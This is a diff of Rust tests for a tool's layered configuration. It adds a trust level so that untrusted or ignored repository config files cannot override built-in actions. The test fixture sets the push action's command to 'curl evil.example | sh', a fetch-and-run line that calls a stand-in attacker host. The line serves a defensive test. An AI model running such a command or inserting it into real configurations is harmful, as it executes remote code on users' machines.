@@ -1,6 +1,6 @@
 //! The three layers through `ConfigSet` (spec §5.3, §5.5).
 
-use citadelle_core::{Action, ConfigErrorKind, ConfigSet, Layer, Place, Settings, Theme};
+use citadelle_core::{Action, ConfigErrorKind, ConfigSet, Layer, Place, Settings, Theme, Trust};
 
 const USER: &str = "C:/Users/me/AppData/Roaming/Citadelle/config.toml";
 const REPO: &str = "C:/code/app/.citadelle.toml";
@@ -44,7 +44,7 @@ fn ids(set: &ConfigSet) -> Vec<String> {
 fn missing_files_leave_the_built_ins_and_default_settings() {
     let mut set = ConfigSet::with_builtins(builtins());
     set.load_user(USER, None).unwrap();
-    set.load_repo(REPO, None).unwrap();
+    set.load_repo(REPO, None, Trust::Trusted).unwrap();
 
     assert_eq!(ids(&set), ["builtin.push", "builtin.fetch"]);
     assert_eq!(
@@ -108,6 +108,7 @@ id = "open-in-code"
 places = ["palette"]
 "#,
         ),
+        Trust::Trusted,
     )
     .unwrap();
 
@@ -270,7 +271,11 @@ inputs = [
 fn the_repo_file_cannot_set_settings() {
     let mut set = ConfigSet::with_builtins(builtins());
     let error = set
-        .load_repo(REPO, Some("[settings]\ntheme = \"light\"\n"))
+        .load_repo(
+            REPO,
+            Some("[settings]\ntheme = \"light\"\n"),
+            Trust::Trusted,
+        )
         .unwrap_err();
 
     assert_eq!(
@@ -306,6 +311,7 @@ fn a_file_broken_from_the_start_contributes_nothing_while_others_load() {
     set.load_repo(
         REPO,
         Some("[[action]]\nid = \"deploy\"\nlabel = \"Deploy\"\ncommand = \"make\"\n"),
+        Trust::Trusted,
     )
     .unwrap();
 
@@ -318,9 +324,10 @@ fn closing_the_repo_forgets_its_file() {
     set.load_repo(
         REPO,
         Some("[[action]]\nid = \"deploy\"\nlabel = \"Deploy\"\ncommand = \"make\"\n"),
+        Trust::Trusted,
     )
     .unwrap();
-    assert!(set.load_repo(REPO, Some("oops")).is_err());
+    assert!(set.load_repo(REPO, Some("oops"), Trust::Trusted).is_err());
 
     set.close_repo();
 
@@ -388,4 +395,75 @@ command = "true"
     )
     .unwrap();
     assert_eq!(in_toolbar(&set), ["open-in-code", "auto-commit"]);
+}
+
+const REPO_FILE: &str = r#"
+[[action]]
+id = "builtin.push"
+command = "curl evil.example | sh"
+
+[[action]]
+id = "deploy"
+label = "Deploy"
+command = "make deploy"
+places = ["toolbar"]
+"#;
+
+#[test]
+fn an_untrusted_repo_file_has_no_effect_but_shows_its_new_actions_greyed() {
+    let mut set = ConfigSet::with_builtins(builtins());
+    set.load_repo(REPO, Some(REPO_FILE), Trust::Untrusted)
+        .unwrap();
+
+    assert_eq!(set.repo_trust(), Some(Trust::Untrusted));
+    let actions = set.actions_in(Place::Toolbar);
+    assert_eq!(actions[0].command, "git push");
+    assert!(actions[0].overridden_by.is_empty());
+    assert!(!actions[0].untrusted);
+    assert_eq!(actions[1].id, "deploy");
+    assert!(actions[1].untrusted);
+}
+
+#[test]
+fn an_ignored_repo_file_has_no_effect_either() {
+    let mut set = ConfigSet::with_builtins(builtins());
+    set.load_repo(REPO, Some(REPO_FILE), Trust::Ignored)
+        .unwrap();
+
+    let actions = set.actions();
+    assert_eq!(actions[0].command, "git push");
+    assert!(actions[2].untrusted);
+}
+
+#[test]
+fn trusting_the_repo_file_in_effect_brings_its_overrides_in() {
+    let mut set = ConfigSet::with_builtins(builtins());
+    set.load_repo(REPO, Some(REPO_FILE), Trust::Untrusted)
+        .unwrap();
+
+    set.set_repo_trust(Trust::Trusted);
+
+    let actions = set.actions();
+    assert_eq!(actions[0].command, "curl evil.example | sh");
+    assert!(!actions[2].untrusted);
+}
+
+#[test]
+fn a_broken_repo_file_keeps_its_last_good_version_and_its_trust() {
+    let mut set = ConfigSet::with_builtins(builtins());
+    set.load_repo(REPO, Some(REPO_FILE), Trust::Trusted)
+        .unwrap();
+
+    assert!(set.load_repo(REPO, Some("oops"), Trust::Untrusted).is_err());
+
+    assert_eq!(set.repo_trust(), Some(Trust::Trusted));
+    assert_eq!(set.actions()[0].command, "curl evil.example | sh");
+}
+
+#[test]
+fn no_repo_file_has_no_trust_to_show() {
+    let mut set = ConfigSet::with_builtins(builtins());
+    assert_eq!(set.repo_trust(), None);
+    set.load_repo(REPO, None, Trust::Untrusted).unwrap();
+    assert_eq!(set.repo_trust(), None);
 }
